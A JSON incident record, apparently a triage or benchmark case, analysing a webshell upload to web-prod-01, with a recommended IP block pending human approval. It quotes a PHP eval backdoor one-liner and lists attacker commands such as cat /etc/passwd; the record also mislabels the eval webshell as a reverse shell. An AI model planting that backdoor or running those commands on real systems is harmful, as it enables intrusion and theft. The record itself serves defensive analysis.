@@ -1,0 +1,25 @@
+{
+  "case_id": "CHAIN-CASE-14",
+  "is_malicious": true,
+  "attack_type": "Malicious_Upload",
+  "risk_level": "HIGH",
+  "attacker_ip": "203.0.113.188",
+  "victim_asset": "web-prod-01",
+  "evidence_log_ids": [
+    "LOG-20261118-1401",
+    "LOG-20261118-1403",
+    "LOG-20261118-1404",
+    "LOG-20261118-1405",
+    "LOG-20261118-1406",
+    "LOG-20261118-1407",
+    "LOG-20261118-1409",
+    "LOG-20261118-1410",
+    "LOG-20261118-1413",
+    "LOG-20261118-1414",
+    "LOG-20261118-1417"
+  ],
+  "attack_chain_summary": "攻击者203.0.113.188于2026-11-18T10:00:05Z起对web-prod-01发起多阶段攻击。第一阶段为侦察：GET /upload.php（LOG-20261118-1401）。第二阶段于10:02:10通过POST /upload.php上传webshell文件c.php（LOG-20261118-1403，载荷含filename=\"c.php\"，大小1721字节）。第三阶段为持续性命令执行：10:40至14:40期间，攻击者通过/uploads/c.php以base64编码参数反复执行系统命令，包括echo探测（LOG-20261118-1404）、id查询（LOG-20261118-1405）、ls /home（LOG-20261118-1407）、cat /etc/passwd（LOG-20261118-1409）、whoami（LOG-20261118-1413）和uname -a（LOG-20261118-1417），其中LOG-20261118-1406通过zeek_http确认c.php存在对外连接至shop.anheng-lab.cn，LOG-20261118-1410通过zeek_conn记录与目标10.0.0.15:443的SF状态连接持续6.1秒。关键持久化步骤发生于14:00:00（LOG-20261118-1414），攻击者通过POST /uploads/c.php上传了PHP后门代码echo \"<?php eval($_POST[x]);?>\"，将c.php升级为永久性反向Shell后门。资产web-prod-01当前不在维护窗口内，角色为web，重要性HIGH，攻击者IP不在处置白名单中；即使处于维护窗口，never_exempt策略对malicious_upload和webshell_access不可豁免。缺少数据库审计和主机进程审计以确认实际数据泄露范围和后门执行结果。",
+  "recommended_action": "block_ip_short_term",
+  "requires_human_approval": true,
+  "unknown_items": "核查记录：已调用seclog_query_logs（case_id=CHAIN-CASE-14, trace_id=CHAIN-CASE-14, time_start=2026-11-18T10:00:05Z, time_end=2026-11-18T15:10:01Z, limit=100, 返回19条）；已调用seclog_search_knowledge（返回5张相关安全卡片KB-W3-MW-003、KB-W3-MW-001、KB-FUT-001、MEM-DEV-020、MEM-DEV-002）；已调用seclog_get_context（asset_id=web-prod-01, at_time=2026-11-18T10:02:10Z）。缺失：1）主机审计日志，无法确认c.php进程级执行和恶意子进程活动；2）数据库审计日志，无法确认实际数据泄露范围和cat /etc/passwd读取结果；3）文件完整性审计，无法确认c.php哈希值和是否被篡改；4）对外连接shop.anheng-lab.cn的DNS解析记录和后续通信内容待核实，无法确认是否为C2回连。"
+}
